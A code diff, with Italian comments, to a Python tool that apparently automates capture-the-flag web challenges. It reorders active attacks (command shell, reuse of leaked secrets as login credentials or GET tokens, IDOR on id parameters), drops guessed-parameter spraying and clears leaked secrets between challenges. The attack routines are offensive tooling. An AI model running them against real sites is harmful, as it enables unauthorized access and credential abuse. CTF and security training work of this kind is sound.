@@ -1397,8 +1397,6 @@ def attack_secret_use(start, inv, got):
     if not secrets:
         return got
     grab = _grab(got)
-    sp = urllib.parse.urlsplit(start)
-    base = f"{sp.scheme}://{sp.netloc}/"
     users = [u for u in (_LOGIN_USER, "admin", "administrator", "root") if u] or ["admin"]
     cap = [80]
 
@@ -1430,8 +1428,7 @@ def attack_secret_use(start, inv, got):
         # 2) secret come token/key in un parametro GET (visto o nome comune)
         tok = {(bu, k) for (bu, k), _ in inv["params"].items()
                if re.search(r'(?i)(token|key|secret|api|auth|sig|code|pass)', k)}
-        tok |= {(base, k) for k in ("token", "key", "secret", "api_key", "auth")}
-        for bu, k in tok:
+        for bu, k in tok:                            # solo parametri REALI (niente nomi inventati -> niente spray)
             for sec in secrets:
                 _, hh, bb, _ = req(bu + ("&" if "?" in bu else "?")
                                    + urllib.parse.urlencode({k: sec}), note=f"secret ?{k}")
@@ -3436,10 +3433,6 @@ def _deep_analysis(start, pages, inv, got):
     attack_source(start, pages, got)                 # legge + puo' pescare la flag
     if got:
         return got
-    for _active in (attack_cmd_shell, attack_secret_use, attack_idor_param):
-        _active(start, inv, got)                     # RIUSO ATTIVO dei reperti: shell adattiva,
-        if got:                                      # secret->login/token, IDOR su ?id=N
-            return got
     if SRC_FOUND:
         print("\n  [1] SORGENTE LETTO — righe che contano (dalla piu' utile):")
         _print_source(_scan_source(SRC_FOUND), SRC_FOUND)
@@ -3450,7 +3443,7 @@ def _deep_analysis(start, pages, inv, got):
         print("\n  [1] nessun sorgente esposto (provati ?source / .bak / .phps).")
         if inv["params"]:
             print("      c'e' un parametro: leggi il sorgente server-side con php://filter (sotto).")
-    sects = _precooked(start, inv, pages)
+    sects = _precooked(start, inv, pages)             # comandi/scaletta: SEMPRE, prima di attaccare
     if sects:
         print("\n  [2] COMANDI PRONTI (copia-incolla, gia' compilati — niente da sostituire):")
         for header, lines in sects:
@@ -3458,6 +3451,10 @@ def _deep_analysis(start, pages, inv, got):
             for ln in lines:
                 print(ln)
     print()
+    for _active in (attack_cmd_shell, attack_secret_use, attack_idor_param):
+        _active(start, inv, got)                      # poi RIUSO ATTIVO dei reperti (puo' pescare la flag)
+        if got:
+            return got
     return got
 
 
@@ -3818,6 +3815,8 @@ def t_auto(url=None, src=None):
     TRACE.clear()                      # ogni analisi riparte pulita (comandi/script)
     WIN.clear()
     HIT.clear()
+    SRC_FOUND.clear()                  # niente leak di sorgenti/secret tra challenge diverse
+    _SRC_SECRETS.clear()
     global _TARGET
     _TARGET = url
     print(f"\n[*] analizzo {url} ...")
